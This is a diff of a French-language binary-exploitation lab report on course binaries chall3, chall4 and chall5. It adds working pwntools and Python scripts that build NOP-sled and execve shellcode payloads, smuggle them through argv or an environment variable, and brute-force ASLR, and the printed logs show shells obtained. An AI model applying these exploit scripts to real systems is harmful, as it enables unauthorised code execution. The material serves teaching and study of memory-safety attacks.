@@ -54,7 +54,7 @@ La comparaison de `chall2.64` et de `chall3` dans Ghidra donne les fonctions
 utilisateur suivantes :
 
 | Fonction | `chall2.64` | `chall3` |
-| --- | ---: | ---: |
+| ---------------------------------- | ---------------------------------: | ------------------------------: |
 | `normalise` | `0x4011d6` | `0x401256` |
 | `win` | `0x401237` | `0x4012b7` |
 | `format` | `0x4013f3` | `0x401512` |
@@ -77,7 +77,7 @@ une fuite et une écriture **dans le même processus**.
 ### Question 3.1.2 - Protections
 
 | Protection | État | Preuve |
-| --- | --- | --- |
+| ------------- | --------- | ------------------------------------------------------------------------------ |
 | Canary | actif | Lecture de `fs:0x28`, sauvegarde en `[rbp-0x8]`, puis vérification et appel à `__stack_chk_fail@plt` dans `format`. |
 | NX | inactif | `GNU_STACK` est en `RWE` ; `NX disabled` avec `checksec.sh` ; `Stack: Executable` et `RWX` avec `pwn checksec`. |
 | PIE | inactif | `No PIE` : adresses fixes. |
@@ -144,7 +144,7 @@ shell ; `id` confirme l'exécution du shellcode.
 **Payload 1 - fuite**
 
 | Entrée | Taille | Rôle |
-| --- | ---: | --- |
+| -------------------- | ---------: | ---------------------------------------------------------------------- |
 | `argv[1] = b"A"` | 1 | Clé XOR non vide de longueur 1. |
 | `b"1\n"` | 2 | Choisir `encrypt`. |
 | `b"AAAA\n"` | 5 | Chaîne valide pour `fgets`. |
@@ -156,7 +156,7 @@ shell ; `id` confirme l'exécution du shellcode.
 Payload de 128 octets envoyé à `config` et lu par `scanf("%s", buffer)` :
 
 | Octets | Taille | Rôle |
-| --- | ---: | --- |
+| -------------------------------------- | --------: | ----------------------------------------------------- |
 | `b"\x90" * 81` | 81 | NOP sled jusqu'au canary (`81 + 23 = 104`). |
 | Shellcode de `bash_shellcode64.c` | 23 | Exécute `execve("/bin//sh", NULL, NULL)`. |
 | `p64(canary)` | 8 | Restaure le canary fuité. |
@@ -170,10 +170,10 @@ est valide, puis `leave; ret` saute dans le NOP sled et exécute le shellcode.
 
 ### Question 3.1.5 - Script
 
-Fichier : [exploit_chall3.py](defenses/exploit_chall3.py), reproduit en annexe A.
+Fichier : [exploit_chall3.py](defenses/exploit_chall3.py), reproduit en [Annexe A](#annexe-a).
 
 | Lignes | Rôle |
-| --- | --- |
+| ------------- | --------------------------------------------------------------------------------------- |
 | 9–20 | Binaire, logging, shellcode fourni et constantes. |
 | 23–25 | Lancement avec la clé `"A"` dans un PTY. |
 | 28–37 | Envoi de `encrypt` et décodage de la fuite. |
@@ -189,11 +189,12 @@ Fichier : [exploit_chall3.py](defenses/exploit_chall3.py), reproduit en annexe A
 
 Environnement : VM Ubuntu 26.04 du cours (`slb@jeb-ubuntu-2026`), ASLR système actif.
 
-    $ cat /proc/sys/kernel/randomize_va_space
-    2
+```bash
+cat /proc/sys/kernel/randomize_va_space
+2
+```
 
-Shellcode utilisé : `bash_shellcode32.c` fourni (28 octets), lu directement depuis le
-fichier source par nos scripts (pas de shellcraft/asm). Scripts (annexe B) : `common.py`
+Shellcode utilisé : `bash_shellcode32.c` fourni (28 octets). Scripts ([Annexe B](#annexe-b)) : `common.py`
 (paramètres et fonctions communes), `check_offset.py`, `exploit_noaslr.py`,
 `median_chall4.py`, `brute.py`.
 
@@ -201,12 +202,14 @@ fichier source par nos scripts (pas de shellcraft/asm). Scripts (annexe B) : `co
 
 **Protections.**
 
-    $ checksec --file=chall4
-    RELRO           STACK CANARY      NX            PIE
-    Partial RELRO   No canary found   NX disabled   No PIE
+```bash
+checksec --file=chall4
+RELRO           STACK CANARY      NX            PIE
+Partial RELRO   No canary found   NX disabled   No PIE
 
-    $ readelf -lW chall4 | grep -i stack
-      GNU_STACK      0x000000 0x00000000 0x00000000 0x00000 0x00000 RWE 0x10
+readelf -lW chall4 | grep -i stack
+  GNU_STACK      0x000000 0x00000000 0x00000000 0x00000 0x00000 RWE 0x10
+```
 
 Pas de canary, pas de PIE, et le segment `GNU_STACK` a les droits **RWE** : la pile est
 exécutable (binaire compilé avec `-z execstack`). Un shellcode placé sur la pile peut donc
@@ -215,22 +218,24 @@ exécutable (binaire compilé avec `-z execstack`). Un shellcode placé sur la p
 **Analyse.** Le programme ne contient que deux fonctions utilisateur : `main` appelle
 `bufferSample(argv[1])`.
 
-    0x080491d7 <+30>:  push   eax                       ; argv[1]
-    0x080491d8 <+31>:  call   0x8049186 <bufferSample>
+```text
+0x080491d7 <+30>:  push   eax                       ; argv[1]
+0x080491d8 <+31>:  call   0x8049186 <bufferSample>
 
-    Dump of assembler code for function bufferSample:
-    0x08049186 <+0>:   push   ebp
-    0x08049187 <+1>:   mov    ebp,esp
-    0x08049189 <+3>:   sub    esp,0x408
-    0x08049192 <+12>:  push   DWORD PTR [ebp+0x8]       ; src = argv[1]
-    0x08049195 <+15>:  lea    eax,[ebp-0x408]           ; dest = buffer
-    0x0804919b <+21>:  push   eax
-    0x0804919c <+22>:  call   0x8049050 <strcpy@plt>
-    0x080491a7 <+33>:  lea    eax,[ebp-0x408]
-    0x080491ad <+39>:  push   eax
-    0x080491ae <+40>:  call   0x8049060 <puts@plt>
-    0x080491b7 <+49>:  leave
-    0x080491b8 <+50>:  ret
+Dump of assembler code for function bufferSample:
+0x08049186 <+0>:   push   ebp
+0x08049187 <+1>:   mov    ebp,esp
+0x08049189 <+3>:   sub    esp,0x408
+0x08049192 <+12>:  push   DWORD PTR [ebp+0x8]       ; src = argv[1]
+0x08049195 <+15>:  lea    eax,[ebp-0x408]           ; dest = buffer
+0x0804919b <+21>:  push   eax
+0x0804919c <+22>:  call   0x8049050 <strcpy@plt>
+0x080491a7 <+33>:  lea    eax,[ebp-0x408]
+0x080491ad <+39>:  push   eax
+0x080491ae <+40>:  call   0x8049060 <puts@plt>
+0x080491b7 <+49>:  leave
+0x080491b8 <+50>:  ret
+```
 
 `bufferSample` copie l'argument dans un buffer situé en `[ebp-0x408]` avec `strcpy`, sans
 contrôle de taille, puis l'affiche avec `puts`.
@@ -238,7 +243,7 @@ contrôle de taille, puis l'affiche avec `puts`.
 Stack frame de `bufferSample` :
 
 | Adresse | Contenu | Taille |
-| --- | --- | --- |
+| ------------------ | --------------------------------------------------------------------- | ------------- |
 | `ebp+0x8` | arg1 : pointeur vers `argv[1]` | 4 |
 | `ebp+0x4` | saved EIP (`0x080491dd`, retour dans `main`) | 4 |
 | `ebp` | saved EBP | 4 |
@@ -248,22 +253,26 @@ La distance entre le début du buffer et saved EIP est donc de 0x408 + 4 = **103
 Vérification dynamique avec `check_offset.py` (motif `cyclic(1100)` en argument, lecture
 d'EIP dans le core dump) :
 
-    [*] Process '.../chall4' stopped with exit code -11 (SIGSEGV)
-        EIP:       0x6b61616a
-    0x6b61616a 1036
+```text
+[*] Process '.../chall4' stopped with exit code -11 (SIGSEGV)
+    EIP:       0x6b61616a
+0x6b61616a 1036
+```
 
 **Exploit sans ASLR.** `exploit_noaslr.py` lit d'abord l'adresse du buffer sous GDB avec
 l'ASLR désactivé, puis lance `chall4` avec `setarch -R` (ASLR désactivé) et le payload
 décrit en Q3.2.2. L'adresse de retour vise le milieu du NOP sled :
 
-    $ python3 exploit_noaslr.py
-    buffer @ 0xffffd5b0  ->  ret = 0xffffd798
-    [+] Starting local process '/usr/bin/setarch'
-    [*] Switching to interactive mode
-    \x90\x90\x90 ... 1\xc0Ph//shh/bin ... BBBBBBBB\x98\xd7\xff\xff
-    $ ls
-    __pycache__  chall3  chall5           common.py    exploit_noaslr.py
-    bof          chall4  check_offset.py  core.101199  pwntools_example_bof.py
+```bash
+python3 exploit_noaslr.py
+buffer @ 0xffffd5b0  ->  ret = 0xffffd798
+[+] Starting local process '/usr/bin/setarch'
+[*] Switching to interactive mode
+\x90\x90\x90 ... 1\xc0Ph//shh/bin ... BBBBBBBB\x98\xd7\xff\xff
+ls
+__pycache__  chall3  chall5           common.py    exploit_noaslr.py
+bof          chall4  check_offset.py  core.101199  pwntools_example_bof.py
+```
 
 On obtient un shell `/bin/sh` (la commande `ls` est exécutée par le shell lancé par le
 shellcode).
@@ -295,7 +304,7 @@ buffer, et l'adresse de retour pointe au milieu du sled.
 Payload (1040 octets, passé en `argv[1]`) :
 
 | # | Octets | Taille | Rôle |
-| --- | --- | --- | --- |
+| ---- | --------------------- | -------- | ------------------------------------------------------------------ |
 | 1 | `\x90` × 976 | 976 | NOP sled : atterrir n'importe où dedans mène au shellcode |
 | 2 | `bash_shellcode32.c` | 28 | `execve("/bin//sh", NULL, NULL)` puis `exit` |
 | 3 | `B` × 32 | 32 | espace de sécurité : le shellcode fait des `push` qui écrivent sous ESP (vers saved EIP) ; sans cet espace, ils écraseraient la fin du shellcode |
@@ -310,30 +319,32 @@ Le script `median_chall4.py` lance `chall4` 1000 fois sous GDB **avec l'ASLR act
 (`set disable-randomization off`), avec un argument de même longueur que le payload final
 (1040 octets), s'arrête sur l'appel à `strcpy` et relève l'adresse du buffer (`$ebp-0x408`).
 
-    $ python3 median_chall4.py argv 1000
-    [argv] n=1000 min=0xff7fcce0 max=0xffffac90 median=0xffc01730
-    spread = 7.99 MiB, distinct = 1000
-    0xff7fcce0 ############ 63
-    0xff87cadc ############# 67
-    0xff8fc8d8 ############# 65
-    0xff97c6d4 ########### 57
-    0xff9fc4d0 ############ 62
-    0xffa7c2cc ############## 71
-    0xffafc0c8 ########### 58
-    0xffb7bec4 ########### 56
-    0xffbfbcc0 ############## 72
-    0xffc7babc ############# 66
-    0xffcfb8b8 ############ 60
-    0xffd7b6b4 ############# 66
-    0xffdfb4b0 ############## 70
-    0xffe7b2ac ######### 48
-    0xffefb0a8 ############# 66
-    0xfff7aea4 ########## 53
+```bash
+python3 median_chall4.py argv 1000
+[argv] n=1000 min=0xff7fcce0 max=0xffffac90 median=0xffc01730
+spread = 7.99 MiB, distinct = 1000
+0xff7fcce0 ############ 63
+0xff87cadc ############# 67
+0xff8fc8d8 ############# 65
+0xff97c6d4 ########### 57
+0xff9fc4d0 ############ 62
+0xffa7c2cc ############## 71
+0xffafc0c8 ########### 58
+0xffb7bec4 ########### 56
+0xffbfbcc0 ############## 72
+0xffc7babc ############# 66
+0xffcfb8b8 ############ 60
+0xffd7b6b4 ############# 66
+0xffdfb4b0 ############## 70
+0xffe7b2ac ######### 48
+0xffefb0a8 ############# 66
+0xfff7aea4 ########## 53
+```
 
 ### Question 3.2.3 - Valeur médiane
 
 | N échantillons | Min | Max | Étendue | Médiane |
-|---|---|---|---|---|
+| -------------------------- | ------------------- | ------------------- | ---------------- | ------------------- |
 | 1000 | `0xff7fcce0` | `0xffffac90` | 7,99 MiB | `0xffc01730` |
 
 La médiane trouvée est **`0xffc01730`**.
@@ -352,12 +363,12 @@ extrême. C'est donc une bonne cible fixe pour le brute force.
 
 ### Question 3.2.4 - Script
 
-Fichiers : `common.py` (fonction `probe`) et `median_chall4.py` (annexe B).
+Fichiers : `common.py` (fonction `probe`) et `median_chall4.py` ([Annexe B](#annexe-b)).
 
 `common.py` :
 
 | Lignes | Rôle |
-| --- | --- |
+| -------- | -------------------------------------------------------------------------------------------- |
 | 3 | chemin absolu du binaire, identique sous GDB et lors des vraies exécutions (même argv[0], donc même position de pile) |
 | 4–5 | offset buffer → saved EIP (1036) et adresse du `call strcpy` |
 | 6–9 | lecture du shellcode depuis `bash_shellcode32.c` (le fichier le contient deux fois, on garde une seule copie de 28 octets) |
@@ -368,7 +379,7 @@ Fichiers : `common.py` (fonction `probe`) et `median_chall4.py` (annexe B).
 `median_chall4.py` :
 
 | Lignes | Rôle |
-| --- | --- |
+| -------- | -------------------------------------------------------------------------------------------- |
 | 3–4 | mode (argv ou env) et nombre d'échantillons |
 | 5 | environnement : vide en mode argv, variable `EGG` en mode env |
 | 6 | argument de 1040 octets, même longueur que le payload (la longueur de argv décale la pile) |
@@ -387,16 +398,18 @@ médiane trouvée en 3.2.2 plus la moitié du sled, `0xffc01730 + 976/2 = 0xffc0
 été exécuté, le shell lancé répond `PWNED`. Sinon, le programme plante (SIGSEGV) et on
 recommence.
 
-    $ cat /proc/sys/kernel/randomize_va_space
-    2
-    $ python3 brute.py argv 0xffc01730
-    [argv] target ret = 0xffc01918
-    [argv] 500 tries, 58 s
-    [argv] 1000 tries, 117 s
-    ...
-    [argv] 3000 tries, 348 s
-    [argv] SHELL after 3086 tries, 358.3 s
-    uid=1002(slb) gid=1002(slb) groups=1002(slb),4(adm),24(cdrom),27(sudo),...
+```bash
+cat /proc/sys/kernel/randomize_va_space
+2
+python3 brute.py argv 0xffc01730
+[argv] target ret = 0xffc01918
+[argv] 500 tries, 58 s
+[argv] 1000 tries, 117 s
+...
+[argv] 3000 tries, 348 s
+[argv] SHELL after 3086 tries, 358.3 s
+uid=1002(slb) gid=1002(slb) groups=1002(slb),4(adm),24(cdrom),27(sudo),...
+```
 
 ### Question 3.2.5 - Résultat
 
@@ -446,11 +459,13 @@ L'adresse de la variable est mesurée comme en 3.2.2, sous GDB avec l'ASLR actif
 l'environnement `{EGG}` : au breakpoint sur `strcpy`, `*(char **)environ` donne l'adresse
 de la chaîne `"EGG=..."` (même principe que `x/100s *((char **)environ)`).
 
-    $ python3 median_chall4.py env 300
-    [env] n=300 min=0xff7e73e4 max=0xfffd83e4 median=0xffbbdbe4
-    spread = 7.94 MiB, distinct = 288
-    $ cut -c8- samples_env.txt | sort | uniq -c
-        300 3e4
+```bash
+python3 median_chall4.py env 300
+[env] n=300 min=0xff7e73e4 max=0xfffd83e4 median=0xffbbdbe4
+spread = 7.94 MiB, distinct = 288
+cut -c8- samples_env.txt | sort | uniq -c
+    300 3e4
+```
 
 Observation : les 300 adresses de `EGG` se terminent toutes par `3e4`. La variable
 d'environnement ne bouge donc que par pages entières de 4 Ko : 8 MiB / 4 Ko = 2^11 = 2048
@@ -463,10 +478,12 @@ d'échantillons, la médiane est la moyenne des deux valeurs centrales.
 
 Le brute force vise le milieu du sled : `0xffbbdbe4 + 4 ("EGG=") + 130028/2 = 0xffbcd9de`.
 
-    $ python3 brute.py env 0xffbbdbe4
-    [env] target ret = 0xffbcd9de
-    [env] SHELL after 88 tries, 10.5 s
-    uid=1002(slb) gid=1002(slb) groups=1002(slb),4(adm),24(cdrom),27(sudo),...
+```bash
+python3 brute.py env 0xffbbdbe4
+[env] target ret = 0xffbcd9de
+[env] SHELL after 88 tries, 10.5 s
+uid=1002(slb) gid=1002(slb) groups=1002(slb),4(adm),24(cdrom),27(sudo),...
+```
 
 ### Question 3.2.7 - Résultat
 
@@ -486,7 +503,7 @@ d'environnement (128 Ko). On utilise un sled de 130 000 octets, 133 fois plus lo
 celui de 3.2.3. L'argument ne contient plus que le padding et l'adresse de retour.
 
 | Méthode | Taille du sled | Probabilité par essai | Essais attendus | Essais mesurés | Durée |
-| --- | --- | --- | --- | --- | --- |
+| ---------- | ------------------ | -------------------------- | ------------------- | ------------------ | --------- |
 | argv | 976 o | ≈ 1/8600 | ≈ 8600 | 3086 | 358 s |
 | env | 130 000 o | ≈ 1/65 | ≈ 65 | 88 | 10,5 s |
 
@@ -539,7 +556,7 @@ Le canary est actif.
 ### Question 3.3.2 - Stack frame de `secure_login`
 
 | Adresse | Contenu | Taille | Remarque |
-| :--------------- | :--------- | :--- | :------------------------- |
+| :----------------------- | :------------ | :------- | :----------------------------------------------------- |
 | `ebp+0x8` | - | - | aucun argument (`secure_login(void)`) |
 | `ebp+0x4` (`0xffffd30c`) | saved EIP | 4 | `0x08048a76` - retour dans `main` |
 | `ebp` (`0xffffd308`) | saved EBP | 4 | EBP de `main` |
@@ -672,6 +689,19 @@ Non la manipulation précédente n'a pas fonctionné car le canary est régéné
 
 Fichier : `exploit_chall5_intermediaire.py`
 
+Le script réalise la fuite et l'exploitation **dans le même processus** : le canary n'est
+donc pas régénéré entre les deux étapes, contrairement à l'exploitation en deux exécutions.
+
+| Lignes | Rôle |
+| ------------- | ---------------------------------------------------------------------------------------- |
+| 13–14 | Démarre le processus et récupère l'adresse de la fonction `win` via `exe.symbols["win"]`. |
+| 16–18 | Envoie un username de 505 `A` puis lit la sortie jusqu'au prompt `Password for user ... : `. Les 505 octets remplissent `username` (500), `local_14` (4) et écrasent l'octet nul bas du canary pour que `printf("%s", username)` continue à lire la pile. |
+| 20–24 | Vérifie le préfixe `Password for user ` et que le début du corps correspond bien à `body.startswith(b'A' * 505)`. |
+| 26–28 | Extrait `body[505:-3]` : retire les 505 `A` et le suffixe `" : "`. Vérifie que 3 octets ont été fuités ; sinon relance, car un octet nul dans le canary aurait tronqué la chaîne. |
+| 30–31 | Reconstruit le canary 32 bits avec `u32(b"\x00" + leak[:3])` : l'octet bas est toujours `0x00` et les 3 octets fuités complètent la valeur. |
+| 33–37 | Construit le payload envoyé comme mot de passe : `1008` `A` (password 504 + username 500 + `local_14` 4), puis `p32(canary)` pour restaurer le canary, `12` `B` (padding 4 + saved EDI 4 + saved EBP 4), et enfin `p32(win)` qui écrase saved EIP. |
+| 39–40 | Envoie le payload et passe en mode interactif : le `ret` de `secure_login` saute dans `win` dans le même processus. |
+
 Voir le code complet dans l'[Annexe C-1](#annexe-c-1)
 
 ### Question 3.3.10 - Flag affiché ? Sinon pourquoi ?
@@ -699,7 +729,7 @@ Voir le code complet dans l'[Annexe C-2](#annexe-c-2)
 
 # Annexes - sources
 
-## Annexe A - `exploit_chall3.py`
+## Annexe A - `exploit_chall3.py`  {#annexe-a}
 
 ```python
 #!/usr/bin/env python3
@@ -789,10 +819,179 @@ else:
     io.interactive()
 ```
 
-## Annexe B - `median_chall4.py`, `brute_argv.py`, `brute_env.py`
+## Annexe B - scripts pour `chall4` (3.2) {#annexe-b}
+
+**common.py :**
 
 ```python
-# [...]
+#!/usr/bin/env python3
+import os, re, subprocess
+BIN = os.path.abspath(os.path.join(os.path.dirname(os.path.abspath(__file__)), "chall4"))
+OFFSET = 1036          # buffer -> saved EIP (0x408 + 4)
+CALL_STRCPY = 0x804919c  # address of the "call strcpy@plt" instruction
+with open(os.path.join(os.path.dirname(__file__), "..", "shellcodes", "bash_shellcode32.c")) as f:
+    _hex = re.findall(r"\\x[0-9a-fA-F]{2}", f.read())[:28]
+    SHELLCODE = bytes(int(h[2:], 16) for h in _hex)
+assert len(SHELLCODE) == 28
+
+GDB = "/usr/bin/gdb"
+SLED_LEN = 976           # NOP sled in the argv payload
+ENV_SLED_LEN = 130000    # NOP sled in the EGG environment variable
+PAYLOAD_LEN = 1040       # 976 + 28 shellcode + 32 safety + 4 saved EIP
+
+
+def probe(arg, env=None, aslr=True):
+    """Renvoie (adresse du buffer, adresse de environ[0]) sous GDB."""
+    env = {} if env is None else env
+    cmd = [GDB, "-q", "-batch"]
+    for c in ["set pagination off", "set confirm off", "set startup-with-shell off",
+              f"set disable-randomization {'off' if aslr else 'on'}",
+              "unset environment LINES", "unset environment COLUMNS",
+              f"break *{CALL_STRCPY:#x}", "run",
+              'printf "BUF=%#x\\n", $ebp-0x408',
+              'printf "ENV=%#x\\n", *(char **)environ', "kill", "quit"]:
+        cmd += ["-ex", c]
+    out = subprocess.run(cmd + ["--args", BIN, arg], env=env, stdout=subprocess.PIPE, stderr=subprocess.STDOUT, timeout=30).stdout
+    buf = int(re.search(rb"BUF=(0x[0-9a-fA-F]+)", out).group(1), 16)
+    env0 = int(re.search(rb"ENV=(0x[0-9a-fA-F]+|0)", out).group(1), 16)
+    return buf, env0
+```
+
+**check_offset.py :**
+
+```python
+#!/usr/bin/env python3
+"""Verifie l'offset buffer -> saved EIP avec un motif cyclique et un core dump."""
+
+from pwn import *
+
+from common import BIN
+
+exe = context.binary = ELF(BIN, checksec=False)
+
+io = process([BIN, cyclic(1100)])
+io.wait()
+
+core = io.corefile
+eip = core.eip
+print(f"    EIP:       {eip:#x}")
+print(f"{eip:#x} {cyclic_find(eip)}")
+```
+
+**exploit_noaslr.py :**
+
+```python
+#!/usr/bin/env python3
+"""Exploit chall4 avec l'ASLR desactivee (setarch -R)."""
+
+from pwn import *
+
+from common import BIN, PAYLOAD_LEN, SHELLCODE, SLED_LEN, probe
+
+exe = context.binary = ELF(BIN, checksec=False)
+
+buf, _ = probe(b"A" * PAYLOAD_LEN, env={}, aslr=False)
+ret = buf + SLED_LEN // 2
+
+payload = b"\x90" * SLED_LEN + SHELLCODE + b"B" * 32 + p32(ret)
+assert len(payload) == PAYLOAD_LEN
+assert b"\x00" not in payload
+
+print(f"buffer @ {buf:#x}  ->  ret = {ret:#x}", flush=True)
+io = process(["/usr/bin/setarch", "-R", BIN, payload], env={})
+io.interactive()
+```
+
+**median_chall4.py :**
+
+```python
+#!/usr/bin/env python3
+import statistics, sys, common
+mode = sys.argv[1] if len(sys.argv) > 1 else "argv"
+n = int(sys.argv[2]) if len(sys.argv) > 2 else 1000
+env = {} if mode == "argv" else {"EGG": b"\x90" * common.ENV_SLED_LEN + common.SHELLCODE}
+arg = b"A" * common.PAYLOAD_LEN  # même longueur que le payload final
+
+addrs = sorted(common.probe(arg, env=env)[1 if mode == "env" else 0] for _ in range(n))
+median = statistics.median(addrs)
+print(f"[{mode}] n={n} min={min(addrs):#x} max={max(addrs):#x} median={int(median):#x}")
+print(f"spread = {(max(addrs) - min(addrs)) / 1024 / 1024:.2f} MiB, distinct = {len(set(addrs))}")
+width = (max(addrs) - min(addrs)) // 16 + 1
+for i in range(16):
+    lo = min(addrs) + i * width
+    cnt = sum(lo <= a < lo + width for a in addrs); print(f"{lo:#x} {'#' * (cnt // 5)} {cnt}")
+open(f"samples_{mode}.txt", "w").write("".join(f"{a:#x}\n" for a in addrs))
+```
+
+**brute.py :**
+
+```python
+#!/usr/bin/env python3
+"""Brute force de l'ASLR de chall4 (mode argv ou env)."""
+
+import struct
+import subprocess
+import sys
+import time
+
+import common
+
+
+def main():
+    if len(sys.argv) < 3 or sys.argv[1] not in ("argv", "env"):
+        raise SystemExit(f"usage: {sys.argv[0]} argv|env <adresse mediane>")
+
+    mode = sys.argv[1]
+    median = int(sys.argv[2], 0)
+
+    if mode == "argv":
+        target = median + common.SLED_LEN // 2
+        arg = b"\x90" * common.SLED_LEN + common.SHELLCODE + b"B" * 32
+        arg += struct.pack("<I", target)
+        env = {}
+    else:
+        target = median + 4 + (common.ENV_SLED_LEN + len(common.SHELLCODE)) // 2
+        arg = b"A" * common.OFFSET + struct.pack("<I", target)
+        env = {"EGG": b"\x90" * common.ENV_SLED_LEN + common.SHELLCODE}
+
+    assert len(arg) == common.PAYLOAD_LEN
+    assert b"\x00" not in arg
+    print(f"[{mode}] target ret = {target:#x}", flush=True)
+
+    start = time.monotonic()
+    tries = 0
+    try:
+        while True:
+            tries += 1
+            proc = subprocess.Popen(
+                [common.BIN, arg],
+                stdin=subprocess.PIPE,
+                stdout=subprocess.PIPE,
+                stderr=subprocess.DEVNULL,
+                env=env,
+            )
+            try:
+                out, _ = proc.communicate(b"echo PWNED; id; exit\n", timeout=1)
+            except subprocess.TimeoutExpired:
+                proc.kill()
+                out, _ = proc.communicate()
+
+            if b"PWNED" in out:
+                elapsed = time.monotonic() - start
+                print(f"[{mode}] SHELL after {tries} tries, {elapsed:.1f} s", flush=True)
+                text = out.decode("latin1", errors="replace")
+                tail = text.split("PWNED", 1)[1].strip("\r\n")
+                if tail:
+                    print(tail, flush=True)
+                return
+            if tries % 500 == 0:
+                print(f"[{mode}] {tries} tries, {time.monotonic() - start:.0f} s", flush=True)
+    except KeyboardInterrupt:
+        print(f"\n[{mode}] interrompu apres {tries} essais", flush=True)
+
+
+if __name__ == "__main__":
+    main()
 ```
 
 \newpage
